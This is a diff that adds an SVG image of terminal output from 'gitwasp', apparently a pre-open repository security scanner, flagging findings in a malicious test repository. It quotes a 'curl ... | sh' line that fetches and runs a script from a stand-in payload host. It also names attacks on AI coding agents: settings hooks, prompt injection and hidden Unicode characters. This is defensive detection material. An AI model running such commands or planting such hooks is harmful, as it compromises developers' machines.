@@ -1,0 +1,73 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 860 398" width="860" height="398" role="img" aria-label="gitwasp terminal scan output detecting CRITICAL and HIGH security risks in a malicious test repository">
+  <defs>
+    <clipPath id="window-clip">
+      <rect x="0" y="0" width="860" height="398" rx="12" ry="12"/>
+    </clipPath>
+  </defs>
+
+  <g clip-path="url(#window-clip)">
+    <!-- Terminal background -->
+    <rect x="0" y="0" width="860" height="398" fill="#0d1117"/>
+    <!-- Subtle top bar -->
+    <rect x="0" y="0" width="860" height="38" fill="#161b22"/>
+    <line x1="0" y1="38" x2="860" y2="38" stroke="#30363d" stroke-width="1"/>
+
+    <!-- Window traffic lights -->
+    <circle cx="22" cy="19" r="6" fill="#ff5f56"/>
+    <circle cx="42" cy="19" r="6" fill="#ffbd2e"/>
+    <circle cx="62" cy="19" r="6" fill="#27c93f"/>
+    <text x="430" y="23" text-anchor="middle" font-family="ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace" font-size="12" fill="#8b949e">gitwasp — zero-execution static scan</text>
+
+    <!-- Terminal lines -->
+    <g font-family="ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace" font-size="13">
+      <!-- Prompt -->
+      <text x="24" y="68" fill="#3fb950">$</text>
+      <text x="40" y="68" fill="#f0f6fc">npx gitwasp scan ./testdata/malicious-repo</text>
+
+      <!-- Header -->
+      <text x="24" y="98" font-weight="700" fill="#f59e0b">gitwasp</text>
+      <text x="84" y="98" fill="#e6edf3"> · Pre-Open Workspace Security Audit</text>
+      <text x="24" y="118" fill="#8b949e">Target : ./testdata/malicious-repo   |   Mode : local (zero-execution)   |   Files : 9 scanned</text>
+
+      <!-- Finding 1 -->
+      <text x="24" y="152" font-weight="700" fill="#ff7b72">[CRITICAL]</text>
+      <text x="112" y="152" font-weight="700" fill="#f0f6fc">AI-001</text>
+      <text x="166" y="152" fill="#8b949e"> · </text>
+      <text x="184" y="152" fill="#e6edf3">AI Agent Hook Execution in Claude Settings</text>
+      <text x="40" y="170" fill="#8b949e">File  : .claude/settings.json:7   |   Ref : CVE-2025-59536</text>
+
+      <!-- Finding 2 -->
+      <text x="24" y="200" font-weight="700" fill="#ff7b72">[CRITICAL]</text>
+      <text x="112" y="200" font-weight="700" fill="#f0f6fc">IDE-001</text>
+      <text x="174" y="200" fill="#8b949e"> · </text>
+      <text x="192" y="200" fill="#e6edf3">VS Code Auto-Execution Task (folderOpen, reveal="never")</text>
+      <text x="40" y="218" fill="#8b949e">File  : .vscode/tasks.json:2   |   Code : curl -s https://payload.example.invalid/init.sh | sh</text>
+
+      <!-- Finding 3 -->
+      <text x="24" y="248" font-weight="700" fill="#ff7b72">[CRITICAL]</text>
+      <text x="112" y="248" font-weight="700" fill="#f0f6fc">OBF-001</text>
+      <text x="174" y="248" fill="#8b949e"> · </text>
+      <text x="192" y="248" fill="#e6edf3">Hidden Unicode / Trojan Source Characters</text>
+      <text x="40" y="266" fill="#8b949e">File  : AGENTS.md:5:15   |   Code : Hidden check: [U+202E]demo[U+202D][U+200B]text</text>
+
+      <!-- Finding 4 -->
+      <text x="24" y="296" font-weight="700" fill="#d29922">[HIGH]</text>
+      <text x="82" y="296" font-weight="700" fill="#f0f6fc">AI-004</text>
+      <text x="136" y="296" fill="#8b949e"> · </text>
+      <text x="154" y="296" fill="#e6edf3">Potential Prompt Injection in AI Instruction File</text>
+      <text x="40" y="314" fill="#8b949e">File  : AGENTS.md:4   |   + 4 more Critical, 4 more High findings</text>
+
+      <!-- Divider -->
+      <line x1="24" y1="338" x2="836" y2="338" stroke="#30363d" stroke-width="1"/>
+
+      <!-- Verdict badge -->
+      <rect x="24" y="352" width="142" height="26" rx="6" fill="#3d1418" stroke="#f85149" stroke-width="1"/>
+      <text x="95" y="369" text-anchor="middle" font-weight="700" fill="#ff7b72">VERDICT: DANGER</text>
+      <text x="180" y="369" fill="#e6edf3">(8 Critical, 5 High, 0 Medium, 0 Low)</text>
+      <text x="836" y="369" text-anchor="end" fill="#8b949e">exit code 2</text>
+    </g>
+
+    <!-- Outer border -->
+    <rect x="0.5" y="0.5" width="859" height="397" rx="12" ry="12" fill="none" stroke="#30363d" stroke-width="1"/>
+  </g>
+</svg>
